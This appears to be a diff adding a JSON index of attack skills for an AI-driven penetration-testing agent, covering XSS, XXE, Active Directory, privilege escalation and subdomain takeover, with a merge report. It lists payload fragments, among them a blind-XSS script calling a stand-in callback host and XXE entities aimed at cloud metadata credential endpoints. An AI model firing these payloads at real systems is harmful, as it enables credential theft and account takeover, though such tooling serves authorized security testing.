+    "execute_curl> -s \"https://target.tld/path?q=rdmnXSS9173rdmn\"",
+    "<svg onload=alert(1)>",
+    "[].constructor.constructor('alert(1)')()",
+    "<noscript><p title=\"</noscript><img src=x onerror=alert(1)>\">",
+    "kali_shell> interactsh-client -v -o /tmp/oast-RUN.log",
+    "\"><script src=https://UNIQUE.oast.tld/x.js></script>"
+   ],
+   "triggers": [
+    "\"Find reflected XSS on the search parameter and prove cookie theft.\"",
+    "\"There is a stored XSS in the comment field, escalate it to an admin takeover.\"",
+    "\"Confirm DOM XSS from `location.hash` in this SPA.\"",
+    "\"Plant a blind XSS payload in the support ticket and catch the callback.\"",
+    "\"Bypass the CSP / the WAF that is stripping `<script>`.\"",
+    "\"The input lands inside a JS string, break out and execute.\""
+   ],
+   "boundaries": [
+    "vs. `cve_exploit` (built-in): a named XSS CVE in a specific product belongs to `cve_exploit` when the user gives the CVE ID. Discovery and manual weaponization ",
+    "**CVE handoff.** A named XSS CVE in a specific product belongs to `cve_exploit` when the user gives the CVE ID. This skill stays on discovery and manual weaponi"
+   ],
+   "sources": [
+    "xss_exploitation"
+   ]
+  },
+  "xxe": {
+   "keywords": [
+    "xml external entity",
+    "entity",
+    "system entity",
+    "xinclude",
+    "xi:include",
+    "xslt document",
+    "parameter entity",
+    "external dtd",
+    "oob xxe",
+    "blind xxe",
+    "billion laughs",
+    "svg upload xxe",
+    "docx xxe",
+    "ooxml entity",
+    "saml xml",
+    "soap entity",
+    "xml-rpc entity",
+    "xml parser",
+    "libxml2 entity",
+    "xerces entity"
+   ],
+   "steps": [
+    "Phase 1: Reconnaissance (Informational)",
+    "Phase 2: Exploitation",
+    "2.1 Inline general entity (file disclosure)",
+    "2.2 SSRF through entity resolution",
+    "2.3 Out-of-band parameter entity (blind XXE)",
+    "2.4 XInclude (entities disabled, transclusion still open)",
+    "2.5 XSLT abuse against transform pipelines",
+    "2.6 Protocol wrappers",
+    "2.7 Encoding and DOCTYPE bypasses",
+    "2.8 Special transports",
+    "2.9 SVG and Office documents",
+    "2.10 Entity expansion (run only on explicit operator authorization)",
+    "Phase 3: Post-Exploitation"
+   ],
+   "payloads": [
+    "MATCH (e:Endpoint)",
+    "MATCH (p:Parameter) WHERE p.project_id = $project_id",
+    "curl -sk -X POST \"https://<target>/<endpoint>\" \\",
+    "interactsh-client -v -o /tmp/xxe-oast-RUN.hits >/tmp/xxe-oast-RUN.out 2>&1 &",
+    "<?xml version=\"1.0\"?>",
+    "<!DOCTYPE r [<!ENTITY xxe SYSTEM \"http://127.0.0.1:2375/version\">]>",
+    "<!DOCTYPE r [<!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\">]>",
+    "<!DOCTYPE r [<!ENTITY xxe SYSTEM \"http://169.254.170.2/v2/credentials\">]>"
+   ],
+   "triggers": [
+    "Reading server files through `<!ENTITY>` declarations referencing `file://` resources",
+    "Reaching internal services or cloud metadata via `SYSTEM \"http://...\"` entities",
+    "Out-of-band XXE through external DTDs and parameter entities (blind file/data exfiltration)",
+    "XInclude (`xi:include`) abuse where general entity resolution is hardened but transclusion is open",
+    "XSLT `document()`, `xsl:import`, `xsl:include` abuse against report/transform engines",
+    "Probing SVG renderers, OOXML/ODF parsers, SAML ACS endpoints, SOAP/XML-RPC services"
+   ],
+   "boundaries": [],
+   "sources": [
+    "xxe"
+   ]
+  }
+ },
+ "new_skills": [
+  {
+   "id": "active_directory_attack",
+   "title": "Active Directory Attack Skill",
+   "cwe": "",
+   "triggers": [
+    "\"Assess <DOMAIN> from our current network access without credentials.\"",
+    "\"We have a domain user; prioritize Kerberoasting, BloodHound and AD-CS.\"",
+    "\"Use verified local admin on <TARGET> to assess a path into the domain.\"",
+    "\"Check whether this principal can DCSync and validate the authorized domain objective.\"",
+    "vs. [local_privilege_escalation](local_privilege_escalation.md) (community): same-host Linux root or Windows SYSTEM from an existing shell belongs there. Stay h",
+    "vs. `brute_force_credential_guess` (built-in): a standalone password attack belongs there. This skill routes domain-specific ticket acquisition and the associat",
+    "vs. `cve_exploit` (built-in): exploitation of a named CVE as the primary request belongs there. Directory misconfiguration and prerequisite-driven chain selecti",
+    "vs. `rce` (built-in): obtaining the initial execution foothold belongs there. Domain access may instead be provided by an already reachable network path; do not"
+   ],
+   "keywords": [
+    "active directory domain attack",
+    "domain attack chain",
+    "as-rep prerequisite routing",
+    "domain-user kerberoast",
+    "bloodhound path to da",
+    "ad-cs enrollment path",
+    "replication-rights validation",
+    "local-admin to domain pivot.",
+    "active directory",
+    "kerberoast",
+    "as-rep",
+    "asrep",
+    "bloodhound",
+    "dcsync",
+    "winrm",
+    "domain admin",
+    "域内提权",
+    "域渗透",
+    "kerbrute",
+    "ntlm relay",
+    "gpp"
+   ],
+   "boundaries": [
+    "SPN-bearing accounts and permitted ticket acquisition: route to Kerberoasting. A service ticket is evidence of roasting exposure, not proof of recovered credent",
+    "Unknown privilege path: route to BloodHound Path to DA. Begin with the smallest suitable collection; use `bhgraph` for local analysis. Collection is a snapshot,",
+    "Reachable certificate services: route to AD-CS ESC discovery. Check actual enrollment rights, template/CA settings and certificate mapping prerequisites before "
+   ],
+   "steps": [
+    "Phase 1: Establish Domain Context and Prerequisites (Informational)",
+    "Phase 2: Route by Current Access (Exploitation)",
+    "A. No credentials",
+    "B. Valid domain user",
+    "C. Local administrator on a host",
+    "D. Replication rights confirmed",
+    "Phase 3: Verify and Re-route After Each Gain (Exploitation)",
+    "Phase 4: Safe Exit and Scope Limits"
+   ],
+   "payloads": [
+    "# Reachable domain services, no credential: context, then a bounded user list"
+   ],
+   "expected_evidence": [],
+   "stop_conditions": [],
+   "false_positive_notes": []
+  },
+  {
+   "id": "local_privilege_escalation",
+   "title": "Local Privilege Escalation Attack Skill",
+   "cwe": "",
+   "triggers": [
+    "\"We have a shell on <TARGET>; escalate the local user to root.\"",
+    "\"Use the existing Windows session to reach SYSTEM.\"",
+    "\"Enumerate local privilege escalation from this foothold.\"",
+    "\"After switching users, check what the new account can access locally.\"",
+    "vs. `cve_exploit` (built-in): a request to validate or exploit a named CVE belongs there. Stay here for host-led vector selection; if a CVE becomes the selected",
+    "vs. `brute_force_credential_guess` (built-in): password guessing, spraying, and cracking as the primary objective belong there. This workflow starts from an exi",
+    "vs. [active_directory_attack](active_directory_attack.md) (community): domain principals, Kerberos, directory ACLs and domain-wide attack paths belong there. A ",
+    "vs. `rce` (built-in): obtaining initial execution belongs there. If there is no working foothold, report the missing prerequisite instead of treating sandbox ex"
+   ],
+   "keywords": [
+    "existing foothold",
+    "local privilege escalation",
+    "low-privilege shell to root",
+    "local user to system",
+    "local token elevation",
+    "post-foothold enumeration",
+    "re-enumerate after identity change.",
+    "本地提权",
+    "提权",
+    "linpeas",
+    "winpeas",
+    "suid",
+    "sudo",
+    "capabilities",
+    "内核提权",
+    "kernel exploit",
+    "cron 提权",
+    "计划任务提权",
+    "sudo -l"
+   ],
+   "boundaries": [],
+   "steps": [
+    "Phase 1: Confirm Foothold and Selective Enumeration (Informational)",
+    "Phase 2: Select and Exercise One Vector (Exploitation)",
+    "Phase 3: Verify Identity and Re-enumerate (Exploitation)",
+    "Phase 4: Limits and Safe Exit"
+   ],
+   "payloads": [
+    "id; uname -a; cat /etc/os-release",
+    "whoami /all"
+   ],
+   "expected_evidence": [],
+   "stop_conditions": [],
+   "false_positive_notes": []
+  },
+  {
+   "id": "subdomain_takeover",
+   "title": "Subdomain Takeover Attack Skill",
+   "cwe": "",
+   "triggers": [
+    "\"Find dangling subdomains pointing at unclaimed cloud resources\"",
+    "\"Test for subdomain takeover across `*.target.tld`\"",
+    "\"Hunt CNAMEs to GitHub Pages / Heroku / S3 / Azure / Fastly / Shopify / Vercel / Netlify / CloudFront that respond with the provider's unclaimed-resource page\"",
+    "\"Check NS delegation takeovers (orphaned nameservers, expired delegated domains)\"",
+    "\"Probe MX records pointing at decommissioned mail providers\"",
+    "\"Verify whether a CDN alt-domain claim works without TXT proof\"",
+    "\"Demonstrate trust chain impact: cookie pivot, OAuth callback hijack, CSP whitelist abuse from a taken-over subdomain\"",
+    "\"Audit subzy / takeover fingerprints across the recon-graph subdomain inventory\""
+   ],
+   "keywords": [
+    "subdomain takeover",
+    "dangling cname",
+    "dangling dns",
+    "dangling alias",
+    "orphaned ns",
+    "ns delegation takeover",
+    "dangling mx",
+    "cname pointing to",
+    "unclaimed bucket",
+    "unclaimed s3",
+    "unclaimed github pages",
+    "unclaimed heroku",
+    "unclaimed azure app service",
+    "unclaimed cloudfront",
+    "unclaimed fastly",
+    "unclaimed shopify",
+    "unclaimed vercel",
+    "unclaimed netlify",
+    "alternate domain",
+    "can-i-take-over-xyz",
+    "fingerprint takeover",
+    "subjack",
+    "subzy",
+    "takeover poc",
+    "子域接管",
+    "cname 接管",
+    "域名接管",
+    "takeover"
+   ],
+   "boundaries": [
+    "Not community `api_testing`: API testing covers JWT / GraphQL / REST / 403-bypass on a live application. Subdomain takeover terminates before the application la",
+    "**Authorization first.** Registering a resource (bucket, app, domain, certificate) on a third-party provider creates a contractual relationship between you and "
+   ],
+   "steps": [
+    "Phase 1: Reconnaissance (Informational)",
+    "Phase 2: Exploitation",
+    "2.1 Storage and static-site hosting (S3, GCS, Azure Blob, GitHub/GitLab Pages, Netlify, Vercel)",
+    "2.2 CDN alternate-domain claim (CloudFront, Fastly, Azure CDN, KeyCDN, Bunny)",
+    "2.3 NS delegation takeover (highest impact)",
+    "2.4 Mail-surface takeover (dangling MX)",
+    "2.5 OAuth / SSO trust-chain proof",
+    "2.6 Cookie / CORS / CSP impact (read-only proof)",
+    "2.7 Cache-poisoning chain (gated)",
+    "2.8 CT / TLS proof (always cheap, always runs)",
+    "Phase 3: Post-Exploitation"
+   ],
+   "payloads": [
+    "MATCH (s:Subdomain)-[:HAS_VULNERABILITY]->(v:Vulnerability {source: 'takeover_scan'})",
+    "MATCH (d:Domain)-[:HAS_SUBDOMAIN]->(s:Subdomain)",
+    "execute_subfinder -d <root> -all -json -silent",
+    "subfinder -d <root> -all -silent -o /tmp/subs.txt",
+    "execute_amass enum -d <root> -active -brute -timeout 10 -o /tmp/subs_amass.txt",
+    "dnsx -l /tmp/subs_all.txt -a -aaaa -cname -ns -mx -txt -resp -silent -json -o /tmp/dnsx.json",
+    "# execute_code",
+    "while read host; do"
+   ],
+   "expected_evidence": [],
+   "stop_conditions": [],
+   "false_positive_notes": []
+  }
+ ],
+ "report": [
+  {
+   "slug": "active_directory_attack",
+   "title": "Active Directory Attack Skill",
+   "cwe": "",
+   "verdict": "NEW",
+   "nearest": null,
+   "overlap": 0,
+   "dup": "",
+   "kw": 8,
+   "steps": 8,
+   "payloads": 1
+  },
+  {
+   "slug": "ade_scoper",
+   "title": "PURPLE TEAM SKILL: ADE Detection-Aware Emulation Scoper",
+   "cwe": "",
+   "verdict": "NEW",
+   "nearest": null,
+   "overlap": 0,
+   "dup": "",
+   "kw": 0,
+   "steps": 0,
+   "payloads": 1
+  },
+  {
+   "slug": "api_testing",
+   "title": "API Security Testing Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→api_testing",
+   "nearest": "jwt",
+   "overlap": 0.14,
+   "dup": "",
+   "kw": 24,
+   "steps": 7,
+   "payloads": 8
+  },
+  {
+   "slug": "auth_session_attacks",
+   "title": "Authentication and Session Attacks Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→auth_session",
+   "nearest": "auth_session",
+   "overlap": 0.14,
+   "dup": "",
+   "kw": 24,
+   "steps": 6,
+   "payloads": 2
+  },
+  {
+   "slug": "bfla_exploitation",
+   "title": "ATTACK SKILL: BROKEN FUNCTION-LEVEL AUTHORIZATION (BFLA)",
+   "cwe": "",
+   "verdict": "MERGE→bfla",
+   "nearest": "bfla",
+   "overlap": 0.04,
+   "dup": "",
+   "kw": 20,
+   "steps": 0,
+   "payloads": 8
+  },
+  {
+   "slug": "broken_access_control",
+   "title": "Broken Access Control Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→idor_bola",
+   "nearest": null,
+   "overlap": 0,
+   "dup": "",
+   "kw": 19,
+   "steps": 8,
+   "payloads": 2
+  },
+  {
+   "slug": "idor_bola_exploitation",
+   "title": "IDOR / BOLA Exploitation Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→idor_bola",
+   "nearest": "idor_bola",
+   "overlap": 0.22,
+   "dup": "",
+   "kw": 16,
+   "steps": 12,
+   "payloads": 8
+  },
+  {
+   "slug": "insecure_deserialization",
+   "title": "Insecure Deserialization Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→deserialization",
+   "nearest": "deserialization",
+   "overlap": 0.04,
+   "dup": "",
+   "kw": 24,
+   "steps": 9,
+   "payloads": 8
+  },
+  {
+   "slug": "insecure_file_uploads",
+   "title": "Insecure File Uploads Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→file_upload",
+   "nearest": "file_upload",
+   "overlap": 0.07,
+   "dup": "",
+   "kw": 24,
+   "steps": 14,
+   "payloads": 8
+  },
+  {
+   "slug": "local_privilege_escalation",
+   "title": "Local Privilege Escalation Attack Skill",
+   "cwe": "",
+   "verdict": "NEW",
+   "nearest": null,
+   "overlap": 0,
+   "dup": "",
+   "kw": 7,
+   "steps": 4,
+   "payloads": 2
+  },
+  {
+   "slug": "mass_assignment",
+   "title": "Mass Assignment Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→mass_assignment",
+   "nearest": "mass_assignment",
+   "overlap": 0.03,
+   "dup": "",
+   "kw": 21,
+   "steps": 13,
+   "payloads": 8
+  },
+  {
+   "slug": "path_traversal",
+   "title": "Path Traversal Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→path_traversal",
+   "nearest": "path_traversal",
+   "overlap": 0.14,
+   "dup": "",
+   "kw": 24,
+   "steps": 7,
+   "payloads": 1
+  },
+  {
+   "slug": "php2shell_upload_progress",
+   "title": "php2shell Upload-Progress Exposure Check (CVE-2026-109618 / CVE-2026-109619)",
+   "cwe": "",
+   "verdict": "MERGE→file_upload",
+   "nearest": null,
+   "overlap": 0,
+   "dup": "",
+   "kw": 18,
+   "steps": 3,
+   "payloads": 3
+  },
+  {
+   "slug": "request_smuggling",
+   "title": "HTTP Request Smuggling Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→request_smuggling",
+   "nearest": "request_smuggling",
+   "overlap": 0.2,
+   "dup": "",
+   "kw": 23,
+   "steps": 7,
+   "payloads": 3
+  },
+  {
+   "slug": "sqli_exploitation",
+   "title": "SQL Injection Exploitation Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→sqli",
+   "nearest": "sqli",
+   "overlap": 0.03,
+   "dup": "",
+   "kw": 24,
+   "steps": 8,
+   "payloads": 8
+  },
+  {
+   "slug": "ssrf_exploitation",
+   "title": "SSRF Exploitation Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→ssrf",
+   "nearest": "ssrf",
+   "overlap": 0.07,
+   "dup": "",
+   "kw": 23,
+   "steps": 7,
+   "payloads": 2
+  },
+  {
+   "slug": "ssti",
+   "title": "Server-Side Template Injection Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→ssti",
+   "nearest": "ssti",
+   "overlap": 0.24,
+   "dup": "",
+   "kw": 24,
+   "steps": 12,
+   "payloads": 8
+  },
+  {
+   "slug": "subdomain_takeover",
+   "title": "Subdomain Takeover Attack Skill",
+   "cwe": "",
+   "verdict": "NEW",
+   "nearest": null,
+   "overlap": 0,
+   "dup": "",
+   "kw": 24,
+   "steps": 11,
+   "payloads": 8
+  },
+  {
+   "slug": "xss_exploitation",
+   "title": "XSS Exploitation Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→xss",
+   "nearest": "xss",
+   "overlap": 0.1,
+   "dup": "",
+   "kw": 24,
+   "steps": 9,
+   "payloads": 8
+  },
+  {
+   "slug": "xxe",
+   "title": "XXE Attack Skill",
+   "cwe": "",
+   "verdict": "MERGE→xxe",
+   "nearest": "xxe",
+   "overlap": 0.08,
+   "dup": "",
+   "kw": 22,
+   "steps": 13,
+   "payloads": 8
+  }
+ ],
+ "excluded": [
+  "ade_scoper"
+ ]
+}
